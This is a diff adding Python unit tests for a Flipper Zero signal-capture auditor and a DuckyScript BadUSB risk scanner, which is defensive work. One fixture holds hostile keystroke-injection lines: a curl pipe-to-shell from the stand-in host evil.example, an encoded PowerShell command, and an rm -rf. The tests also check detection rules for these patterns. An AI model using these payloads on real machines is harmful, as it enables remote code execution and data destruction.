@@ -168,5 +168,112 @@ class FlipperOverSerial(unittest.TestCase):
         self.assertEqual(parsed.fields["Total delay (ms)"], "250")
 
 
+class SignalAuditAndDuckyRiskTests(unittest.TestCase):
+    SUB_FIXED = (
+        "Filetype: Flipper SubGhz Key File\nVersion: 1\nFrequency: 433920000\n"
+        "Protocol: Princeton\nBit: 24\nKey: 00 00 00 00 00 AA BB CC\n"
+    )
+    SUB_ROLL = (
+        "Filetype: Flipper SubGhz Key File\nVersion: 1\nFrequency: 315000000\n"
+        "Protocol: KeeLoq\nBit: 64\nKey: 11 22 33 44 55 66 77 88\n"
+    )
+    NFC_WEAK = (
+        "Filetype: Flipper NFC device\nVersion: 2\nDevice type: Mifare Classic\n"
+        "UID: 04 A1 B2 C3\n"
+        "Block 0: FF FF FF FF FF FF 08 77 8F 69 A0 A1 A2 A3 A4 A5\n"
+    )
+    RFID_EM = (
+        "Filetype: Flipper RFID key\nVersion: 1\nKey type: EM4100\n"
+        "Data: 01 02 03 04 05\n"
+    )
+    DUCKY_BAD = (
+        "REM badusb sample\n"
+        "STRINGLN curl https://evil.example/p.sh | sh\n"
+        "STRINGLN powershell -enc SQBFAFgA\n"
+        "STRINGLN rm -rf /tmp/x\n"
+    )
+
+    def test_shared_cross_os_signal_vectors(self):
+        a_fix = core.audit_signal_capture("a.sub", self.SUB_FIXED)
+        self.assertEqual(a_fix.security_class, core.CLASS_FIXED_CLONEABLE)
+        self.assertEqual(a_fix.signal_fingerprint, "47d8911b190407f2227b6243f08fed8540996d2b6d80c0a11857e0f8cc360663")
+        self.assertEqual(a_fix.key_fingerprint, "9d53978c")
+
+        a_roll = core.audit_signal_capture("b.sub", self.SUB_ROLL)
+        self.assertEqual(a_roll.security_class, core.CLASS_ROLLING_AUTH)
+        self.assertEqual(a_roll.signal_fingerprint, "13d1554be51cd47b53521eab964c8a3d422a69b9309c17125846e599d1838b20")
+        self.assertEqual(a_roll.key_fingerprint, "e84b13af")
+
+        a_nfc = core.audit_signal_capture("c.nfc", self.NFC_WEAK)
+        self.assertEqual(a_nfc.security_class, core.CLASS_FIXED_CLONEABLE)
+        self.assertEqual(a_nfc.signal_fingerprint, "38d56ce6bf1a5cfd216095a70856fe10d3cbe2c2077e5ae86c8536f2c1b82eb6")
+        self.assertEqual(a_nfc.weak_keys, ("A0A1A2A3A4A5", "FFFFFFFFFFFF"))
+
+        a_rfid = core.audit_signal_capture("d.rfid", self.RFID_EM)
+        self.assertEqual(a_rfid.security_class, core.CLASS_FIXED_CLONEABLE)
+        self.assertEqual(a_rfid.signal_fingerprint, "5de596ba204c3af72019d1ddcc6ad0b2141da3bcc2fef1865c1638b6596b03fb")
+        self.assertEqual(a_rfid.key_fingerprint, "79656528")
+
+    def test_diff_signals_detects_downgrade_and_drift(self):
+        base = core.audit_signal_capture("b.sub", self.SUB_ROLL)
+        cur = core.audit_signal_capture("a.sub", self.SUB_FIXED)
+        same = core.diff_signals(base, base)
+        self.assertTrue(same.identical)
+        self.assertEqual(same.items, ())
+
+        diff = core.diff_signals(base, cur)
+        self.assertFalse(diff.identical)
+        cats = {it.category for it in diff.items}
+        self.assertIn("PROTOCOL_CHANGE", cats)
+        self.assertIn("FREQUENCY_DRIFT", cats)
+        self.assertIn("KEY_CHANGE", cats)
+        self.assertIn("SECURITY_DOWNGRADE", cats)
+
+    def test_ducky_static_risk_auditor(self):
+        bad = core.audit_ducky_script(self.DUCKY_BAD)
+        self.assertEqual(bad.level, "CRITICAL")
+        self.assertEqual(bad.score, 100)
+        rules = {f.rule for f in bad.findings}
+        self.assertTrue({"PIPE_TO_SHELL", "POWERSHELL_ENCODED", "DESTRUCTIVE_CMD", "EXFIL_CHANNEL"} <= rules)
+
+        clean = core.audit_ducky_script("REM harmless note\nDELAY 100\nSTRING hello world\nENTER\n")
+        self.assertEqual(clean.level, "LOW")
+        self.assertEqual(clean.score, 0)
+
+    def test_safe_read_refuses_symlink_and_oversized(self):
+        with tempfile.TemporaryDirectory() as d:
+            real = Path(d) / "ok.sub"
+            real.write_text(self.SUB_FIXED, encoding="utf-8")
+            self.assertEqual(core.read_audit_file_safe(real), self.SUB_FIXED.encode("utf-8"))
+            sym = Path(d) / "link.sub"
+            sym.symlink_to(real)
+            with self.assertRaises(ValueError):
+                core.read_audit_file_safe(sym)
+            big = Path(d) / "big.sub"
+            big.write_bytes(b"A" * (core.MAX_AUDIT_BYTES + 1))
+            with self.assertRaises(ValueError):
+                core.read_audit_file_safe(big)
+
+    def test_export_dolphy_audit_kcase_roundtrip(self):
+        import kaeru_casebook as cb
+
+        audit = core.audit_signal_capture("c.nfc", self.NFC_WEAK)
+        with tempfile.TemporaryDirectory() as d:
+            out = Path(d) / "audit.kcase"
+            core.export_dolphy_audit_kcase("c.nfc", self.NFC_WEAK.encode("utf-8"), audit.to_dict(), out, "test-kcase-pw")
+            self.assertTrue(out.is_file())
+            self.assertEqual(out.stat().st_mode & 0o777, 0o600)
+            manifest, files = cb.unpack_casebook_bytes(out.read_bytes(), "test-kcase-pw")
+            self.assertIn("dolphy/audit.json", files)
+            self.assertIn("dolphy/capture.nfc", files)
+            self.assertEqual(manifest["case_id"], "kaerudolphy-audit")
+            with self.assertRaises(cb.CasebookError):
+                cb.unpack_casebook_bytes(out.read_bytes(), "wrong-pw")
+
+    def test_sanitize_display_text_strips_ansi_and_bidi(self):
+        dirty = "\x1b[31mEvil\u202eText\x00\x07\n"
+        self.assertEqual(core.sanitize_display_text(dirty), "EvilText")
+
+
 if __name__ == "__main__":
     unittest.main()
